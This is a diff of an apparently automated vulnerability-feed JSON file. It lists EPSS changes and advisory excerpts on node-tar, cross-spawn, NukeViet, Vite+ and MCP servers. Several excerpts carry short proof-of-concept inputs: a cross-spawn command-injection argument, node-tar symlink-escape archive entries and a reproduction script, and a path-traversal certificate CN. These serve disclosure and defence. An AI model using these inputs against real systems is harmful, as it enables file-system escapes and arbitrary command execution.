@@ -1,127 +1,153 @@
 {
-  "generated": "2026-12-01T08:00:34.995775+00:00",
-  "total": 29,
-  "kev": 2,
-  "zero_day": 2,
+  "generated": "2026-12-02T09:38:40.533280+00:00",
+  "total": 25,
+  "kev": 0,
+  "zero_day": 3,
   "enriched": 0,
   "high_epss": 1,
   "my_stack": 5,
-  "run_id": "46602966854",
+  "run_id": "46852835764",
   "changes": [
     {
+      "kind": "epss_crossed",
+      "cve": "CVE-2026-102764",
+      "title": null,
+      "link": null,
+      "threshold": 0.5,
+      "old_epss": 0.03154,
+      "new_epss": 0.60662
+    },
+    {
+      "kind": "epss_crossed",
+      "cve": "CVE-2026-109618",
+      "title": null,
+      "link": null,
+      "threshold": 0.5,
+      "old_epss": 0.45083,
+      "new_epss": 0.99999
+    },
+    {
+      "kind": "epss_crossed",
+      "cve": "CVE-2026-109619",
+      "title": null,
+      "link": null,
+      "threshold": 0.5,
+      "old_epss": 0.20754,
+      "new_epss": 0.99999
+    },
+    {
+      "kind": "epss_crossed",
+      "cve": "CVE-2026-123903",
+      "title": null,
+      "link": null,
+      "threshold": 0.1,
+      "old_epss": 0.09228,
+      "new_epss": 0.20709
+    },
+    {
+      "kind": "epss_crossed",
+      "cve": "CVE-2026-129448",
+      "title": null,
+      "link": null,
+      "threshold": 0.5,
+      "old_epss": 0.24159,
+      "new_epss": 0.51769
+    },
+    {
+      "kind": "epss_crossed",
+      "cve": "CVE-2026-40217",
+      "title": null,
+      "link": null,
+      "threshold": 0.5,
+      "old_epss": 0.2063,
+      "new_epss": 0.83124
+    },
+    {
+      "kind": "epss_crossed",
+      "cve": "CVE-2026-59309",
+      "title": null,
+      "link": null,
+      "threshold": 0.5,
+      "old_epss": 0.02284,
+      "new_epss": 0.56032
+    },
+    {
+      "kind": "epss_crossed",
+      "cve": "CVE-2026-59726",
+      "title": null,
+      "link": null,
+      "threshold": 0.1,
+      "old_epss": 0.06244,
+      "new_epss": 0.36425
+    },
+    {
+      "kind": "epss_crossed",
+      "cve": "CVE-2026-76461",
+      "title": null,
+      "link": null,
+      "threshold": 0.1,
+      "old_epss": 0.03285,
+      "new_epss": 0.4016
+    },
+    {
+      "kind": "epss_crossed",
+      "cve": "CVE-2026-90436",
+      "title": null,
+      "link": null,
+      "threshold": 0.5,
+      "old_epss": 0.06551,
+      "new_epss": 0.6022
+    },
+    {
       "kind": "new_stack_hit",
-      "cve": "CVE-2026-134019",
-      "title": "PyTables: Remote code execution via auto-unpickled HDF5 attributes",
-      "link": "https://github.com/advisories/GHSA-3r7g-mq96-7hhc",
+      "cve": "CVE-2026-123125",
+      "title": "Symfony: Ip Constraint public/private Modes Accept IPv4-Mapped and IPv4-Compatible IPv6 Addresses: SSRF Filter Bypass",
+      "link": "https://github.com/advisories/GHSA-4qpf-57w4-m3wc",
       "stack_match": [
-        "python"
+        "linux"
       ]
     },
     {
       "kind": "new_stack_hit",
-      "cve": "CVE-2026-137182",
-      "title": "Tinyauth: Nginx authentication bypass via spoofed X-Original-URL header",
-      "link": "https://github.com/advisories/GHSA-vx8c-f5hh-c8pf",
+      "cve": "CVE-2026-140014",
+      "title": "cookie: Private cookie nonces can repeat in processes that fork",
+      "link": "https://github.com/advisories/GHSA-8wcq-xq25-7fhm",
       "stack_match": [
-        "nginx"
-      ]
-    },
-    {
-      "kind": "new_stack_hit",
-      "cve": "CVE-2026-137199",
-      "title": "cross-spawn: Command injection on Windows when spawning batch files",
-      "link": "https://github.com/advisories/GHSA-ghv9-86vm-4v8m",
-      "stack_match": [
-        "node.js",
         "windows"
       ]
     },
     {
       "kind": "new_stack_hit",
-      "cve": "CVE-2026-94597",
-      "title": "NukeViet CMS: Remote Code Execution via image-upload bypass chain (PHP short-tag detection bypass + double-extension filename)",
-      "link": "https://github.com/advisories/GHSA-2cvj-x8hg-6wcq",
+      "cve": "CVE-2026-140099",
+      "title": "Forge: RSA multi-prime private keys are read as two-prime keys, and signatures leak a factor of the modulus",
+      "link": "https://github.com/advisories/GHSA-w73w-hhm4-q25p",
       "stack_match": [
-        "nginx"
+        "node.js"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-140244",
+      "title": "node-tar: Symlink containment bypass via nested symlink + '..' (lexical linkpath check)",
+      "link": "https://github.com/advisories/GHSA-mhqm-9wj8-w7r4",
+      "stack_match": [
+        "docker"
       ]
     }
   ],
   "findings": [
     {
-      "id": "https://thehackernews.com/2026/12/hackers-exploit-rejetto-hfs-to-target.html",
-      "title": "Hackers Exploit Rejetto HFS to Target Check Point Servers as CISA Flags Two Flaws",
-      "summary": "The U.S. Cybersecurity and Infrastructure Security Agency (CISA) on Monday added two security flaws impacting Rejetto HTTP File Server (HFS) and TYPO3 to its Known Exploited Vulnerabilities (KEV) catalog, citing evidence of active exploitation.\n\nThe vulnerabilities are listed below -\n\n\n  CVE-2026-61500 (CVSS v4 score: 9.3) - A use of cryptographically weak pseudo-random number generator",
-      "link": "https://thehackernews.com/2026/12/hackers-exploit-rejetto-hfs-to-target.html",
-      "published": "2026-12-01T05:10:24+00:00",
-      "source": "The Hacker News Security",
+      "id": "https://www.bleepingcomputer.com/news/security/cisa-orders-feds-to-patch-critical-hfs-flaw-exploited-in-attacks-by-thursday/",
+      "title": "CISA orders federal agencies to patch HFS servers by Thursday",
+      "summary": "The US Cybersecurity and Infrastructure Security Agency (CISA) ordered government agencies on Monday to patch a critical Rejetto HFS (HTTP File Server) flaw that hackers are exploiting in the wild. [...]",
+      "link": "https://www.bleepingcomputer.com/news/security/cisa-orders-feds-to-patch-critical-hfs-flaw-exploited-in-attacks-by-thursday/",
+      "published": "2026-12-01T13:08:08+00:00",
+      "source": "Bleeping Computer",
       "tags": [
         "news",
-        "zeroday"
+        "malware"
       ],
-      "cve_ids": [
-        "CVE-2026-61500"
-      ],
-      "in_kev": true,
-      "kev_date_added": "2026-11-30",
-      "kev_due_date": "2026-12-03",
-      "kev_vendor": "Rejetto",
-      "kev_product": "HTTP File Server (HFS)",
-      "kev_ransomware": false,
-      "is_zero_day": true,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.02274,
-      "epss_percentile": 0.8382,
-      "stack_match": []
-    },
-    {
-      "id": "https://research.checkpoint.com/2026/30th-november-threat-intelligence-report/",
-      "title": "30th November \u2013 Threat Intelligence Report",
-      "summary": "For the latest discoveries in cyber research for the week of 30th November, please download our Threat Intelligence Bulletin. TOP ATTACKS AND BREACHES The US Air Force\u2019s computing platform has been breached by attackers who reportedly exploited an undisclosed software vulnerability. The incident disrupted application migrations and software updates, potentially exposing sensitive military, personnel, and [\u2026] The post 30th November \u2013 Threat Intelligence Report appeared first on Check Point Research .",
-      "link": "https://research.checkpoint.com/2026/30th-november-threat-intelligence-report/",
-      "published": "2026-11-30T14:54:33+00:00",
-      "source": "Check Point Research",
-      "tags": [
-        "network",
-        "checkpoint",
-        "research",
-        "threat-intel"
-      ],
-      "cve_ids": [
-        "CVE-2026-76466",
-        "CVE-2026-123903",
-        "CVE-2026-120705",
-        "CVE-2026-129243",
-        "CVE-2026-134624"
-      ],
-      "in_kev": true,
-      "kev_date_added": "2026-11-20",
-      "kev_due_date": "2026-11-23",
-      "kev_vendor": "Cisco",
-      "kev_product": "Expressway Series",
-      "kev_ransomware": false,
-      "is_zero_day": true,
-      "is_high_severity": false,
-      "is_priority_product": false,
-      "epss": 0.09228,
-      "epss_percentile": 0.96093,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-94563",
-      "title": "NukeViet CMS: Authenticated path traversal to arbitrary file write via S/MIME certificate CN in SMTP settings",
-      "summary": "## Summary\nWhen an authenticated non-super administrator (settings-module admin) adds an S/MIME signing certificate via the `smimeadd` handler (`admin/settings/smtp.php:220-296`), the on-disk output filename is derived **entirely from the certificate's X.509 Subject CN** with only `str_replace('@','__')` applied. Because an X.509 CN may legally contain `/` and `..`, an attacker who crafts a self-signed cert with a traversal CN writes attacker-controlled PEM data to an attacker-chosen path (constrained to `.key`/`.crt`/`.pem` extensions, within already-existing writable directories).\n\nThis is a distinct, unpatched sink \u2014 the write-side analogue of a previously fixed delete-side path-traversal class \u2014 in a file the prior fix never touched.\n\n## Root Cause\n`admin/settings/smtp.php` `smimeadd` handler:\n- `openssl_pkcs12_read` + `openssl_x509_parse` extract the Subject CN (:268).\n- The ONLY transform is `$email_name = str_replace('@','__', trim(CN))` (:269). No `basename`, `realpath`, `nv_is_file`, `dirname`, `strpos`, or allowlist regex between the CN and the sinks (grep of :244-296 confirms).\n- `file_put_contents(NV_ROOTDIR.'/data/certs/'.$email_name.'.{key,crt,pem}', <attacker PEM>)` at :283/:284/:287.\n- `/` and `..` in the CN survive `openssl_x509_parse` verbatim (empirically verified with OpenSSL 3 + PHP): `CN=../../config/config` \u2192 resolved write path `/data/certs/../../config/config.crt`, escaping `data/certs`.\n- Reachability: `smtp.php:12` gate is `NV_IS_MODADMIN`; `op=smtp` is unconditional in `$allow_func` (`admin/settings/functions.php:16`). The `settings` module is seeded (`install/data.php:18`) with `act_1=1, act_2=1, act_3=0`, so it is reachable by default to a level-2 SPADMIN (non-GODADMIN).\n- The `smimesign` purpose guard (:256) is satisfied by `extendedKeyUsage=emailProtection`; `checkss` is a per-user CSRF token \u2014 neither constrains the CN.\n\n## Impact\nArbitrary-directory file write (existing writable dirs, `.key`/`.crt`/`.pem` extension, attacker-control",
-      "link": "https://github.com/advisories/GHSA-j79f-jrwm-2f2h",
-      "published": "2026-11-30T20:29:56Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-94563"
-      ],
+      "cve_ids": [],
       "in_kev": false,
       "kev_date_added": null,
       "kev_due_date": null,
@@ -131,21 +157,20 @@
       "is_zero_day": true,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.00434,
-      "epss_percentile": 0.29459,
+      "epss": null,
+      "epss_percentile": null,
       "stack_match": []
     },
     {
-      "id": "https://www.wiz.io/blog/wiz-workstation-sensor-public-preview",
-      "title": "Securing the Agentic Endpoint: Wiz Workstation Sensor Enters Public Preview",
-      "summary": "Map workstation-to-cloud blast radius, catch rogue coding agents drifting from user intent, and stop malicious packages before they lead to  cloud breaches.",
-      "link": "https://www.wiz.io/blog/wiz-workstation-sensor-public-preview",
-      "published": "2026-11-30T17:08:00+00:00",
-      "source": "Wiz Research",
+      "id": "https://seclists.org/fulldisclosure/2026/Dec/3",
+      "title": "Android Setup Wizard pre-provisioned state escape (Pixel, Samsung, Motorola, others), unpatched, vendor Won't Fix",
+      "summary": "Posted by Major Johnson on Dec 01 Hi all, I'm publishing research on escaping the Android Setup Wizard (OOBE) before a device is provisioned. Google closed my report as Won't Fix, and current retail devices are still affected. Summary On a new or factory-reset device, three independent entry vectors leave the device in a pre-provisioned state (user_setup_complete=0, device_provisioned=0) with interactive access. From there, APKs can be installed and run, permissions...",
+      "link": "https://seclists.org/fulldisclosure/2026/Dec/3",
+      "published": "2026-12-01T21:01:49+00:00",
+      "source": "Full Disclosure",
       "tags": [
-        "cloud",
-        "research",
-        "misconfig"
+        "disclosure",
+        "exploit"
       ],
       "cve_ids": [],
       "in_kev": false,
@@ -162,18 +187,44 @@
       "stack_match": []
     },
     {
-      "id": "https://thehackernews.com/2026/12/hackers-target-critical-wp-rocket-flaw.html",
-      "title": "Hackers Target Critical WP Rocket Flaw Allowing Unauthenticated Remote Code Execution",
-      "summary": "Threat actors are actively exploiting a newly patched critical security flaw in the WP Rocket caching plugin for WordPress.\n\nThe vulnerability, tracked as CVE-2026-125812, is rated 9.8 on the CVSS scoring system. It affects all versions of the plugin prior to version 3.24.2, which was released on November 19, 2026. According to WP Rocket's website, the premium caching plugin is used by more",
-      "link": "https://thehackernews.com/2026/12/hackers-target-critical-wp-rocket-flaw.html",
-      "published": "2026-12-01T06:20:22+00:00",
-      "source": "The Hacker News Security",
+      "id": "https://seclists.org/fulldisclosure/2026/Dec/1",
+      "title": "0day Rubbish batch 19 - 7 advisories (2 unauthenticated) in closed-source products",
+      "summary": "Posted by disclosure via Fulldisclosure on Dec 01 Hello, We are publishing a batch of seven advisories in closed-source products. Each ships a full root-cause analysis and a working proof of concept; details are in the linked pages and in the repository. Summary: 1. Moxa MGate 5121 - CVSS 9.8 unauthenticated root command execution through the local-log clear page's diff action https://0day-rubbish.com/blog/diff-command-injection-root-rce 2. Moxa MGate 5121 - CVSS 9.8...",
+      "link": "https://seclists.org/fulldisclosure/2026/Dec/1",
+      "published": "2026-12-01T20:58:23+00:00",
+      "source": "Full Disclosure",
       "tags": [
-        "news",
-        "zeroday"
+        "disclosure",
+        "exploit"
+      ],
+      "cve_ids": [],
+      "in_kev": false,
+      "kev_date_added": null,
+      "kev_due_date": null,
+      "kev_vendor": null,
+      "kev_product": null,
+      "kev_ransomware": false,
+      "is_zero_day": true,
+      "is_high_severity": false,
+      "is_priority_product": false,
+      "epss": null,
+      "epss_percentile": null,
+      "stack_match": []
+    },
+    {
+      "id": "CVE-2026-140235",
+      "title": "node-tar parses PAX extended headers by newline-splitting instead of length-delimiting, causing record dropping and forged-field injection",
+      "summary": "### Summary\nnode-tar parses POSIX pax extended headers by splitting the header body on every newline and validating each resulting line's length prefix, instead of consuming length-delimited records as the format specifies. A record whose value contains a newline (which occurs legitimately whenever an archived filename contains a newline) is mishandled two ways: the true record is dropped (the entry falls back to its truncated 100-byte header name), and any post-newline fragment that itself forms a self-valid `<length> key=value` line is applied as a real extended-header field. This is a cross-implementation divergence and an arbitrary PAX-field injection primitive (`path`, `size`, `linkpath`, `mode`, `uid`, `gid`, `mtime`) driven by a single attacker-controlled filename or crafted archive.\n\n### Details\n```ts\n// src/pax.ts:151-167\nconst parseKV = (str) =>\n  str.replace(/\\n$/, '').split('\\n')          // <- splits INSIDE length-valid record values\n     .reduce(parseKVLine, Object.create(null))\nconst parseKVLine = (set, line) => {\n  const n = parseInt(line, 10)\n  // XXX Values with \\n in them will fail this.\n  // Refactor to not be a naive line-by-line parse.\n  if (n !== Buffer.byteLength(line) + 1) return set   // record dropped when its value contained '\\n'\n  line = line.slice((n + ' ').length)\n  // ... a forged '<len> key=value' fragment is then ACCEPTED as a real record\n}\n```\n\nPOSIX pax records are `<len> key=value\\n`, where `<len>` counts the entire record including any newline inside the value. Splitting on `\\n` breaks a record whose value contains a newline into fragments: the leading fragment fails the `n === byteLength+1` check and is discarded, and a trailing fragment such as `24 path=forged-name.txt` passes the check and is applied. The maintainer's own in-code `XXX` comment documents the limitation. A related facet in the same parser: numeric fields are coerced with JavaScript `+v` (src/pax.ts:196, 205), so `size=0x10`, `size=1e3`, `size=1.5`, and `size=In",
+      "link": "https://github.com/advisories/GHSA-rgjp-p5j7-w36x",
+      "published": "2026-12-02T01:38:49Z",
+      "source": "GitHub Security Advisories",
+      "tags": [
+        "github",
+        "advisories",
+        "oss"
       ],
       "cve_ids": [
-        "CVE-2026-125812"
+        "CVE-2026-140235"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -184,16 +235,16 @@
       "is_zero_day": false,
       "is_high_severity": true,
       "is_priority_product": false,
-      "epss": 0.01307,
-      "epss_percentile": 0.70681,
+      "epss": null,
+      "epss_percentile": null,
       "stack_match": []
     },
     {
-      "id": "CVE-2026-137199",
-      "title": "cross-spawn: Command injection on Windows when spawning batch files",
-      "summary": "### Impact\n\nOn Windows, `cross-spawn` runs commands that aren't executables (`.exe` or `.com`), such as batch files (`.bat` or `.cmd`), through `cmd.exe`, and escapes the command and its arguments for it.\n\nA batch file that forwards its arguments, e.g. with `%*`, makes `cmd.exe` parse them a second time. `cross-spawn` only accounted for that second parse when the batch file was an npm cmd-shim located in `node_modules/.bin`. For any other batch file, such as `npm.cmd`, globally installed package shims or user batch files, a crafted argument could break out of its quotes and run arbitrary commands:\n\n```js\nconst spawn = require('cross-spawn');\n\n// Runs calc.exe on Windows\nspawn.sync('npm', ['\" & calc & \"']);\n```\n\nThe following were also affected:\n\n- Batch file detection could be bypassed with trailing dots or spaces in the command name (e.g. `tool.bat `), which Windows strips, similar to Node.js' CVE-2024-36138.\n- `%VAR%` in an argument was expanded if an environment variable named `VAR^` existed.\n- `!VAR!` in an argument was expanded if delayed expansion was enabled in the registry.\n\nApplications are affected if they pass untrusted input as arguments to a command that runs through `cmd.exe` on Windows. Other platforms aren't affected, and neither is `options.shell`, which doesn't escape the command or its arguments by design.\n\n### Patches\n\nThis is fixed in `7.1.0` and `6.0.7`. Batch file arguments are now escaped with double quotes, like Rust does since the BatBadBut vulnerability (CVE-2024-24576), `%` is neutralized, `cmd.exe` runs with `/e:on /v:off`, batch files are detected after stripping trailing dots and spaces, and line breaks, which `cmd.exe` can't escape, are rejected with a `TypeError`.\n\nSome limitations can't be fixed by any escaping, such as batch files that use `%~1` unquoted. Please see the \"Windows argument escaping\" section of the README.\n\n### Workarounds\n\nValidate untrusted input so that only a safe subset is allowed, and call executables directly r",
-      "link": "https://github.com/advisories/GHSA-ghv9-86vm-4v8m",
-      "published": "2026-12-01T02:58:48Z",
+      "id": "CVE-2026-140244",
+      "title": "node-tar: Symlink containment bypass via nested symlink + '..' (lexical linkpath check)",
+      "summary": "### Summary\n\nnode-tar checks that a symlink's target stays inside `cwd`, but the check is lexical. It runs `path.resolve(dirname, linkpath)`, which collapses `..` without following symlinks. Entry 1 `s1 -> .` is accepted because its target is cwd. Entry 2 `s2 -> s1/../secret.txt` resolves lexically to `<cwd>/secret.txt` and is accepted too. On disk the kernel resolves `s1` to cwd first and then applies `..`, so `s2` points to `<cwd>/../secret.txt`, outside the extraction root. Repeating `s1/` climbs further. node-tar rejects the direct form (`../secret.txt` gives TAR_ENTRY_ERROR), so it treats outside-pointing symlinks as in scope. This bypasses the linkpath containment added for GHSA-8qq5-rm4j-mr97 and related advisories.\n\n### Affected\n\ntar 7.5.22 (latest). `src/unpack.ts`, the `[STRIPABSOLUTEPATH]` normalize/startsWith('../') check and the `[SYMLINK]` path (`dist/esm/unpack.js` around lines 224-244 and 511-513).\n\n### Reproduction\n\ntar 7.5.22, tar-stream 3.2.2, node 22, Docker with `--network none`. `secret.txt` sits next to the extraction dir.\n\n```js\nconst tar = require('tar'), tarstream = require('tar-stream'), fs = require('fs'), path = require('path');\nconst base = process.argv[2]; const root = path.join(base,'root'); const ext = path.join(root,'ext');\nfs.mkdirSync(root,{recursive:true}); fs.writeFileSync(path.join(root,'secret.txt'),'CANARY\\n');\nconst ents = {\n direct: [{name:'evil',type:'symlink',linkname:'../secret.txt'}],\n dotdot_via_s1: [{name:'s1',type:'symlink',linkname:'.'},{name:'s2',type:'symlink',linkname:'s1/../secret.txt'}],\n hardlink_via_s1: [{name:'s1',type:'symlink',linkname:'.'},{name:'h',type:'link',linkname:'s1/../secret.txt'}],\n hardlink_abs: [{name:'h',type:'link',linkname:path.join(root,'secret.txt')}],\n file_through_link: [{name:'s1',type:'symlink',linkname:'.'},{name:'s2',type:'symlink',linkname:'s1/..'},{name:'s2/pwn.txt',type:'file',data:'X'}],\n};\n(async()=>{ for (const [k,es] of Object.entries(ents)) {\n  fs.rmSync(ext,{recursive:true,",
+      "link": "https://github.com/advisories/GHSA-mhqm-9wj8-w7r4",
+      "published": "2026-12-02T01:10:55Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -201,7 +252,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2026-137199"
+        "CVE-2026-140244"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -215,16 +266,15 @@
       "epss": null,
       "epss_percentile": null,
       "stack_match": [
-        "node.js",
-        "windows"
+        "docker"
       ]
     },
     {
-      "id": "CVE-2026-137190",
-      "title": "Vite+: Shell Command Injection via an Unvalidated Registry Version String",
-      "summary": "## Summary\n\n`vp env use` changes the active runtime for the current terminal by printing shell statements that a wrapper in the user's profile evaluates, so anything in that output is shell code. With no project file selecting a version, Vite+ asks the registry for the latest one, the registry comes from an `.npmrc` inside the project directory, and the reply is interpolated into an export statement unquoted and unchecked. A cloned repository can therefore name a server it controls and answer with a version string carrying shell commands, which run in the developer's shell when that command is given the documented `--no-install` flag.\n\n## Details\n\nThe statement is built by direct interpolation, and the module documents that the wrapper evaluates it:\n\n```rust\nShell::Posix => format!(\"export {variable}={value}\"),       // vp_global_cli/src/commands/env/use.rs:31\nShell::Fish => format!(\"set -gx {variable} {value}\"),       // vp_global_cli/src/commands/env/use.rs:32\n```\n\nNo shell arm quotes or escapes the value. The POSIX, fish and cmd arms add no quotes at all, and the PowerShell and Nushell arms wrap it in double quotes without escaping them (`vp_global_cli/src/commands/env/use.rs:31-35`).\n\nThe value is whatever the registry returned. Vite+ asks for the `latest` dist tag, which is hardcoded rather than typed by the developer, and the reply is passed through unchanged (`vp_global_cli/src/commands/env/package_manager.rs:173` and `vp_pm_cli/src/package_manager.rs:1066-1101`). The only check on the way to the shell inspects the optional integrity suffix, never the version itself (`vp_global_cli/src/commands/env/use.rs:76-93`).\n\nThe same string is validated everywhere else: the dist-tag cache parses it before reuse, and installation rejects it outright (`vp_pm_cli/src/package_manager.rs:1041` and `:1151`). The gap is confined to the one path that prints shell code.\n\nAffected product: Vite+ (VoidZero Inc.), global `vp` command line interface, `env use`\nAffected versions: 0.",
-      "link": "https://github.com/advisories/GHSA-p79r-mf8q-r78h",
-      "published": "2026-12-01T01:35:46Z",
+      "id": "CVE-2026-140245",
+      "title": "node-tar: Symlink linkpath containment bypass via entry paths ending in '/.'",
+      "summary": "### Summary\n\nA relative symlink linkpath is validated against path.posix.dirname(entry.path) but created at path.resolve(cwd, entry.path). An entry named 'x/.' shifts the check's base one level shallower, so one '..' is absorbed by the check and the link still escapes the extraction directory, with default options and no warning. Regression in 7.5.5-7.5.22 (introduced by the #450 fix).\n\n### Details\n\n### Mechanism\n\n`[STRIPABSOLUTEPATH]` resolves a relative `linkpath` against `path.posix.dirname(entry.path)` (`src/unpack.ts:286`), but the link is created at `path.resolve(cwd, entry.path)` (`src/unpack.ts:359`).\n\nFor an entry name ending in `/.`, `dirname` returns a base one level shallower than the directory the link is actually created in. The check therefore normalises `x/../outside/secret.txt` to `outside/secret.txt`, which passes `startsWith('../')` at `:291`, while the kernel resolves the link from `cwd` and lands outside the destination.\n\n### Affected\n\n`>= 7.5.5, <= 7.5.22`. The regression was introduced by `e9a1ddb` (the #450 relative-linkpath fix). `7.5.4` rejects the entry with `linkpath contains '..'`.\n\n### Fix\n\n```ts\nconst base = path.posix.dirname(normalize(entry.path))\n```\n\nUsing the same base the filesystem will use makes the check and the write agree. Verified against a 1,464-pair property corpus: 300 buggy pairs rejected, 0 legitimate pairs rejected, 0 new accepts; 677 existing tests pass.\n\n### Notes\n\nDistinct from GHSA-9ppj-qmqm-q256: that finding is a malicious *linkpath* string (`C:..`); here the linkpath is ordinary and the defect is the entry-path base computation. #450 introduced this code, so it is the regression rather than a duplicate.\n\n### Proof of concept\n\nReproduced against the npm-published `tar@7.5.22` (not only a source checkout), with one archive entry and default options:\n\n```js\n{ path: 'x/.', type: 'SymbolicLink', linkpath: '../outside/secret.txt' }\n```\n\n```\npad    x -> ../outside/secret.txt   realpath resolves outside dest   warnings",
+      "link": "https://github.com/advisories/GHSA-jmj2-9c5q-vw73",
+      "published": "2026-12-02T01:09:38Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -232,7 +282,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2026-137190"
+        "CVE-2026-140245"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -248,11 +298,11 @@
       "stack_match": []
     },
     {
-      "id": "CVE-2026-137188",
-      "title": "PinePaper MCP: Server-side request forgery in URL fetching",
-      "summary": "### Summary\n\nIn @pinepaper.studio/mcp-server 1.6.13 through 1.6.21, tools that fetch a URL taken from their arguments did so from the MCP server process without checking the destination. Internal, loopback and link-local addresses were not refused, redirects were followed without re-checking each hop, and the NAT64 local-use prefix `64:ff9b:1::/48` was not treated as internal. Content from those addresses could be returned to the conversation. Fixed in 1.6.22. - finder - mcp-safeguard ([github.com/SyedAnas01/mcp-safeguard](http://github.com/SyedAnas01/mcp-safeguard)), the open-source MCP security scanner that found issue.\n\n### Details\n\nAffected tools and the version each first fetched URLs server-side:\n\n`pinepaper_import_svg` (url): 1.6.13\n`pinepaper_import_asset` (url): 1.6.13\n`pinepaper_import_image` (an http(s) source): 1.6.13\n`pinepaper_media` and `pinepaper_audio_beats` (an http(s) source): 1.6.14\n`pinepaper_brand_kit` `from_url `(and the requests that page makes): 1.6.18\nBefore 1.6.13 these URLs were handed to the canvas page rather than fetched by the server. The asset-search repositories (Iconify, Font Awesome) fetch fixed hosts and are not affected.\n\n1.6.22 routes every one of these requests through `safeFetch` (dist/utils/safe-fetch.js). It resolves and checks each destination address at every redirect hop, and refuses private, loopback, link-local and NAT64 local-use ranges.\n\n### Proof of concept\n\nServer-side request forgery, including redirect bypass to loopback (CWE-918)\nsrc/tools/handlers.ts, `fetchImageAsDataUrl` (lines 355-375) and `resolveMediaSource` (lines 473-480) call `fetch(url, {redirect: \"follow\"}) `with no scheme, host, or IP filter. These are reached from `pinepaper_import_image`, `inlineSvgImages` (any href in imported SVG content), `pinepaper_media`, and `pinepaper_audio_beats`.\n\nA local test server was set up on 127.0.0.1 to serve an image at one path and return a 302 redirect to an \"internal\" path at another. Calling `pinepaper_import_i",
-      "link": "https://github.com/advisories/GHSA-r32g-3hfv-h4jj",
-      "published": "2026-12-01T01:14:38Z",
+      "id": "CVE-2026-140249",
+      "title": "node-tar: Symlink target escapes the extraction directory through an in-archive symlink chain",
+      "summary": "### Summary\n\nSummary\nWith default options, tar.x() in tar 7.5.5 through 7.5.23 (the latest release) creates a symbolic link that points outside the extraction directory, and raises no warning. The archive needs only a directory and two symlinks. This breaks the README's listed protection that \"Link and SymbolicLink entries are not allowed to target locations outside of the extraction folder.\"\n\nThis is not the TOCTOU case (no one but tar touches the extraction folder) and not an old version: it reproduces on 7.5.23 and on main (eb92e17), with default options.\n\n### Details\n\nx/        Directory\nx/y   ->  ..                    (resolves to cwd: allowed)\nl     ->  x/y/../secret.txt     (checked as cwd/x/secret.txt; really cwd/../secret.txt)\n\n\n - [STRIPABSOLUTEPATH] validates the lexically normalized linkpath, x/secret.txt, which is inside cwd.\n - [SYMLINK] runs ENSURE_NO_SYMLINK on path.resolve(...) of the linkpath, which also removes y/.. before checking, so it never sees that x/y is a symlink.\n - [LINK] then creates the link with the raw linkpath, x/y/../secret.txt. The kernel resolves x/y first (to cwd), then applies .., so l points to cwd/../secret.txt.\n\nRepeating the x/y/ step reaches any absolute path: x/y/ \u00d7 8 followed by ../ \u00d7 16 and etc/hostname fits in the 100-byte ustar linkpath field and points at /etc/hostname. Entry order does not matter; the link can come before or after x/y.\n\nThis is the same chain as the proof of concept in GHSA-83g3-92jg-28cx (CVE-2026-26960). That fix blocked the hardlink created through the chain; the symlink itself is still created. 7.5.3 and 7.5.4 reject it (they refused any .. in a linkpath); the regression came with the relaxation in #450 (\"Allow unpacking symlinks that don't escape cwd\") in 7.5.5. Versions \u2264 7.5.2 also create the link but are already covered by GHSA-8qq5-rm4j-mr97.\n\n\nSuggested fix\n\nCreate the symlink with the same normalized target that [STRIPABSOLUTEPATH] validated, instead of the raw linkpath. Patch against mai",
+      "link": "https://github.com/advisories/GHSA-4pf9-5fpx-xmr6",
+      "published": "2026-12-02T00:57:44Z",
       "source": "GitHub Security Advisories",
       "tags": [
         "github",
@@ -260,7 +310,7 @@
         "oss"
       ],
       "cve_ids": [
-        "CVE-2026-137188"
+        "CVE-2026-140249"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -276,11 +326,11 @@
       "stack_match": []
     },
     {
-      "id": "CVE-2026-137187",
-      "title": "@zereight/mcp-gitlab gitlab_api_request: Project allowlist is silently skipped for any GitLab API path that has no parseable project ID",
-      "summary": "gitlab_api_request (tools/gitlab-api-request.ts) is gated by an operator-configured per-project allowlist (allowedProjectIds) intended to restrict which GitLab projects this MCP server's caller can reach via arbitrary /api/v4 paths.\n\nassertProjectAllowlist (tools/gitlab-api-request.ts:184-204) calls readProjectIdFromApiRelativePath(relativePath) to extract a project ID from the request path, then checks it against the allowlist via projectAllowed(). But when that extraction returns undefined (line 195-197):\n```\n  if (projectId === undefined) {\n    return;\n  }\n```\n...the function returns immediately with no check performed at all. Any /api/v4 path this helper does not recognize as project-scoped (e.g. group-level endpoints under /groups/..., instance-level/admin endpoints, user-level endpoints, or any future API surface not covered by the parser) bypasses the allowlist entirely, for both the initial request (line 302, executeGitLabApiRequestAsync) and the redirect-revalidation path (line 171-173, assertRedirectedApiPathAllowed, which also returns early when relative.length === 0 or the path doesn't resolve to a recognized project segment).\n\nImpact: an operator who configures allowedProjectIds specifically to confine a caller to a known set of GitLab projects gets no actual confinement for any GitLab API surface outside that one path-shape, even though the tool's own design intent (and its error message at line 201, \"Access denied: Project X is not in the allowed project list\") implies allowedProjectIds is a real boundary.\n\nSuggested fix: fail closed (deny) when a project ID cannot be extracted from a path, rather than treating 'could not identify a project' as 'allow'; or explicitly enumerate and allowlist the non-project-scoped endpoints this tool intends to expose.\n\nFound via static analysis of the public repository (commit reviewed: current main as of 2026-10-21). Not tested against a live GitLab instance.",
-      "link": "https://github.com/advisories/GHSA-5xhm-p3jx-2fmc",
-      "published": "2026-12-01T00:53:25Z",
+      "id": "CVE-2026-140250",
+      "title": "node-tar: Symlink containment bypass via chained symlinks lets tar.x() create links that resolve outside the extraction directory (regression since 7.5.5)",
